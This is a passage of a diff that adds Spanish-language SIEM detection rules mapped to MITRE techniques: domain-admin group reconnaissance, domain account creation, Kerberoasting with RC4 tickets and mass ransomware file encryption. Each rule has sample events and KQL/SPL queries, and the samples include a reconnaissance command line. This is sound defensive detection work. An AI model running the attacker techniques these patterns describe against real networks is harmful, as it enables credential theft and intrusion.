+      "severity": "Low",
+      "description": "net group consultando Domain Admins o Enterprise Admins, reconocimiento común tras una intrusión.",
+      "fields": [
+        "ts",
+        "user",
+        "host",
+        "proc"
+      ],
+      "logic": {
+        "where": [
+          {
+            "field": "proc",
+            "op": "contains",
+            "value": "net group"
+          },
+          {
+            "field": "proc",
+            "op": "any_contains",
+            "value": [
+              "domain admins",
+              "enterprise admins"
+            ]
+          }
+        ],
+        "group_by": [],
+        "window_min": 0,
+        "min_count": 1
+      },
+      "false_positives": "Auditorías y herramientas de inventario de TI.",
+      "investigation": "Confirmar si el usuario debía consultar esos grupos.",
+      "examples": {
+        "match": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "mlopez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4688",
+            "action": "",
+            "status": "Success",
+            "proc": "net group \"domain admins\" /domain",
+            "logon": ""
+          }
+        ],
+        "nomatch": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "mlopez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4688",
+            "action": "",
+            "status": "Success",
+            "proc": "net group \"print operators\" /domain",
+            "logon": ""
+          }
+        ]
+      },
+      "origin": "original",
+      "schema_version": "1.0",
+      "siem": {
+        "kql": "SecurityEvent\n| where TimeGenerated >= ago(24h)\n| where CommandLine contains \"net group\"\n| where (CommandLine contains \"domain admins\" or CommandLine contains \"enterprise admins\")\n| project TimeGenerated, Account, Computer, CommandLine",
+        "spl": "index=wineventlog sourcetype=\"WinEventLog:Security\"\n| search Process_Command_Line=\"*net group*\"\n| search (Process_Command_Line=\"*domain admins*\" OR Process_Command_Line=\"*enterprise admins*\")\n| table _time Account_Name ComputerName Process_Command_Line",
+        "status": "generated_not_executed",
+        "note": "Generated from the neutral logic. Not run against a SIEM. Field names are proposals to verify against your schema. Sliding windows are approximated with fixed bins."
+      }
+    },
+    {
+      "id": "SL-ATT-026",
+      "title": "Cuenta de dominio creada",
+      "technique_ids": [
+        "T1136.002"
+      ],
+      "tactic": "persistence",
+      "severity": "High",
+      "description": "Se crea una cuenta en Active Directory (evento 4720).",
+      "fields": [
+        "ts",
+        "user",
+        "host",
+        "eid",
+        "action"
+      ],
+      "logic": {
+        "where": [
+          {
+            "field": "eid",
+            "op": "eq",
+            "value": "4720"
+          }
+        ],
+        "group_by": [],
+        "window_min": 0,
+        "min_count": 1
+      },
+      "false_positives": "Altas legítimas de personal.",
+      "investigation": "Confirmar la solicitud de alta y el responsable.",
+      "examples": {
+        "match": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4720",
+            "action": "Cuenta de usuario creada",
+            "status": "Success",
+            "proc": "",
+            "logon": ""
+          }
+        ],
+        "nomatch": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4624",
+            "action": "",
+            "status": "Success",
+            "proc": "",
+            "logon": ""
+          }
+        ]
+      },
+      "origin": "original",
+      "schema_version": "1.0",
+      "siem": {
+        "kql": "SecurityEvent\n| where TimeGenerated >= ago(24h)\n| where EventID == \"4720\"\n| project TimeGenerated, Account, Computer",
+        "spl": "index=wineventlog sourcetype=\"WinEventLog:Security\"\n| search EventCode=\"4720\"\n| table _time Account_Name ComputerName",
+        "status": "generated_not_executed",
+        "note": "Generated from the neutral logic. Not run against a SIEM. Field names are proposals to verify against your schema. Sliding windows are approximated with fixed bins."
+      }
+    },
+    {
+      "id": "SL-ATT-027",
+      "title": "Kerberoasting: ticket de servicio con cifrado RC4",
+      "technique_ids": [
+        "T1558.003"
+      ],
+      "tactic": "credential-access",
+      "severity": "High",
+      "description": "Se solicita un ticket de servicio (evento 4769) cifrado con RC4 (0x17). Es lo que hace una herramienta de Kerberoasting para luego descifrar la contraseña de la cuenta de servicio offline.",
+      "fields": [
+        "ts",
+        "user",
+        "host",
+        "eid",
+        "enc"
+      ],
+      "logic": {
+        "where": [
+          {
+            "field": "eid",
+            "op": "eq",
+            "value": "4769"
+          },
+          {
+            "field": "enc",
+            "op": "eq",
+            "value": "0x17"
+          }
+        ],
+        "group_by": [],
+        "window_min": 0,
+        "min_count": 1
+      },
+      "false_positives": "Cuentas de servicio antiguas que aún usan RC4; algunas aplicaciones heredadas.",
+      "investigation": "Revisar qué cuenta de servicio fue solicitada y desde qué equipo; rotar su contraseña si hay muchas solicitudes RC4.",
+      "examples": {
+        "match": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "svc-sql",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "eid": "4769",
+            "enc": "0x17"
+          }
+        ],
+        "nomatch": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "svc-sql",
+            "ip": "10.0.0.5",
+            "host": "WS-01",
+            "eid": "4769",
+            "enc": "0x12"
+          }
+        ]
+      },
+      "origin": "original",
+      "schema_version": "1.0",
+      "siem": {
+        "kql": "SecurityEvent\n| where TimeGenerated >= ago(24h)\n| where EventID == \"4769\"\n| where TicketEncryptionType == \"0x17\"\n| project TimeGenerated, Account, Computer",
+        "spl": "index=wineventlog sourcetype=\"WinEventLog:Security\"\n| search EventCode=\"4769\"\n| search Ticket_Encryption_Type=\"0x17\"\n| table _time Account_Name ComputerName",
+        "status": "generated_not_executed",
+        "note": "Generated from the neutral logic. Not run against a SIEM. Field names are proposals to verify against your schema. Sliding windows are approximated with fixed bins."
+      }
+    },
+    {
+      "id": "SL-ATT-028",
+      "title": "Cifrado masivo de archivos: muchas creaciones con extensión de cifrado",
+      "technique_ids": [
+        "T1486"
+      ],
+      "tactic": "impact",
+      "severity": "Critical",
+      "description": "Un mismo equipo crea muchos archivos con extensiones típicas de ransomware (.locked, .encrypted, .crypt, .enc) en pocos minutos.",
+      "fields": [
+        "ts",
+        "host",
+        "eid",
+        "file"
+      ],
+      "logic": {
+        "where": [
+          {
+            "field": "eid",
+            "op": "eq",
+            "value": "11"
+          },
+          {
+            "field": "file",
+            "op": "any_contains",
+            "value": [
+              ".locked",
+              ".encrypted",
+              ".crypt",
+              ".enc"
+            ]
+          }
+        ],
+        "group_by": [
+          "host"
+        ],
+        "window_min": 5,
+        "min_count": 50
+      },
+      "false_positives": "Pocas: copias de seguridad que usan extensiones de este tipo son raras pero posibles.",
+      "investigation": "Aislar el equipo de inmediato, identificar el proceso que crea los archivos y preservar evidencia.",
+      "examples": {
+        "match": [
+          {
+            "ts": "2026-12-07T10:00:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc0.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:01:01Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc1.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:02:02Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc2.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:03:03Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc3.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:04:04Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc4.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:00:05Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc5.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:01:06Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc6.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:02:07Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc7.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:03:08Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc8.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:04:09Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc9.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:00:10Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc10.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:01:11Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc11.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:02:12Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc12.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:03:13Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc13.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:04:14Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc14.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:00:15Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc15.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:01:16Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc16.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:02:17Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc17.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:03:18Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc18.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:04:19Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc19.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:00:20Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc20.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:01:21Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc21.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:02:22Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc22.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:03:23Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc23.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:04:24Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc24.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:00:25Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc25.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:01:26Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc26.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:02:27Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc27.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:03:28Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc28.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:04:29Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc29.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:00:30Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc30.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:01:31Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc31.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:02:32Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc32.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:03:33Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc33.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:04:34Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc34.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:00:35Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc35.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:01:36Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc36.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:02:37Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc37.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:03:38Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc38.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:04:39Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc39.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:00:40Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc40.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:01:41Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc41.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:02:42Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc42.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:03:43Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc43.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:04:44Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc44.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:00:45Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc45.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:01:46Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc46.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:02:47Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc47.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:03:48Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc48.docx.locked"
+          },
+          {
+            "ts": "2026-12-07T10:04:49Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc49.docx.locked"
+          }
+        ],
+        "nomatch": [
+          {
+            "ts": "2026-12-07T10:00:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc0.docx"
+          },
+          {
+            "ts": "2026-12-07T10:01:01Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc1.docx"
+          },
+          {
+            "ts": "2026-12-07T10:02:02Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc2.docx"
+          },
+          {
+            "ts": "2026-12-07T10:03:03Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc3.docx"
+          },
+          {
+            "ts": "2026-12-07T10:04:04Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc4.docx"
+          },
+          {
+            "ts": "2026-12-07T10:00:05Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc5.docx"
+          },
+          {
+            "ts": "2026-12-07T10:01:06Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc6.docx"
+          },
+          {
+            "ts": "2026-12-07T10:02:07Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc7.docx"
+          },
+          {
+            "ts": "2026-12-07T10:03:08Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc8.docx"
+          },
+          {
+            "ts": "2026-12-07T10:04:09Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc9.docx"
+          },
+          {
+            "ts": "2026-12-07T10:00:10Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc10.docx"
+          },
+          {
+            "ts": "2026-12-07T10:01:11Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc11.docx"
+          },
+          {
+            "ts": "2026-12-07T10:02:12Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc12.docx"
+          },
+          {
+            "ts": "2026-12-07T10:03:13Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc13.docx"
+          },
+          {
+            "ts": "2026-12-07T10:04:14Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc14.docx"
+          },
+          {
+            "ts": "2026-12-07T10:00:15Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc15.docx"
+          },
+          {
+            "ts": "2026-12-07T10:01:16Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc16.docx"
+          },
+          {
+            "ts": "2026-12-07T10:02:17Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc17.docx"
+          },
+          {
+            "ts": "2026-12-07T10:03:18Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc18.docx"
+          },
+          {
+            "ts": "2026-12-07T10:04:19Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc19.docx"
+          },
+          {
+            "ts": "2026-12-07T10:00:20Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc20.docx"
+          },
+          {
+            "ts": "2026-12-07T10:01:21Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc21.docx"
+          },
+          {
+            "ts": "2026-12-07T10:02:22Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc22.docx"
+          },
+          {
+            "ts": "2026-12-07T10:03:23Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc23.docx"
+          },
+          {
+            "ts": "2026-12-07T10:04:24Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc24.docx"
+          },
+          {
+            "ts": "2026-12-07T10:00:25Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc25.docx"
+          },
+          {
+            "ts": "2026-12-07T10:01:26Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc26.docx"
+          },
+          {
+            "ts": "2026-12-07T10:02:27Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc27.docx"
+          },
+          {
+            "ts": "2026-12-07T10:03:28Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc28.docx"
+          },
+          {
+            "ts": "2026-12-07T10:04:29Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc29.docx"
+          },
+          {
+            "ts": "2026-12-07T10:00:30Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc30.docx"
+          },
+          {
+            "ts": "2026-12-07T10:01:31Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc31.docx"
+          },
+          {
+            "ts": "2026-12-07T10:02:32Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc32.docx"
+          },
+          {
+            "ts": "2026-12-07T10:03:33Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc33.docx"
+          },
+          {
+            "ts": "2026-12-07T10:04:34Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc34.docx"
+          },
+          {
+            "ts": "2026-12-07T10:00:35Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc35.docx"
+          },
+          {
+            "ts": "2026-12-07T10:01:36Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc36.docx"
+          },
+          {
+            "ts": "2026-12-07T10:02:37Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc37.docx"
+          },
+          {
+            "ts": "2026-12-07T10:03:38Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc38.docx"
+          },
+          {
+            "ts": "2026-12-07T10:04:39Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc39.docx"
+          },
+          {
+            "ts": "2026-12-07T10:00:40Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc40.docx"
+          },
+          {
+            "ts": "2026-12-07T10:01:41Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc41.docx"
+          },
+          {
+            "ts": "2026-12-07T10:02:42Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc42.docx"
+          },
+          {
+            "ts": "2026-12-07T10:03:43Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc43.docx"
+          },
+          {
+            "ts": "2026-12-07T10:04:44Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc44.docx"
+          },
+          {
+            "ts": "2026-12-07T10:00:45Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc45.docx"
+          },
+          {
+            "ts": "2026-12-07T10:01:46Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc46.docx"
+          },
+          {
+            "ts": "2026-12-07T10:02:47Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc47.docx"
+          },
+          {
+            "ts": "2026-12-07T10:03:48Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc48.docx"
+          },
+          {
+            "ts": "2026-12-07T10:04:49Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-FIN-02",
+            "eid": "11",
+            "file": "C:\\Users\\ana\\doc49.docx"
+          }
+        ]
+      },
+      "origin": "original",
+      "schema_version": "1.0",
+      "siem": {
+        "kql": "Event\n| where TimeGenerated >= ago(24h)\n| where EventID == \"11\"\n| where (TargetFilename contains \".locked\" or TargetFilename contains \".encrypted\" or TargetFilename contains \".crypt\" or TargetFilename contains \".enc\")\n| summarize Count = count(), First = min(TimeGenerated) by Computer, bin(TimeGenerated, 5m)\n| where Count >= 50",
+        "spl": "index=sysmon\n| search EventCode=\"11\"\n| search (TargetFilename=\"*.locked*\" OR TargetFilename=\"*.encrypted*\" OR TargetFilename=\"*.crypt*\" OR TargetFilename=\"*.enc*\")\n| bin _time span=5m\n| stats count by host _time\n| where count >= 50",
+        "status": "generated_not_executed",
+        "note": "Generated from the neutral logic. Not run against a SIEM. Field names are proposals to verify against your schema. Sliding windows are approximated with fixed bins. Sysmon fields (TargetFilename, TargetObject) live inside EventData in Sentinel and need parsing first; not validated."
+      }
+    },
+    {
+      "id": "SL-ATT-029",
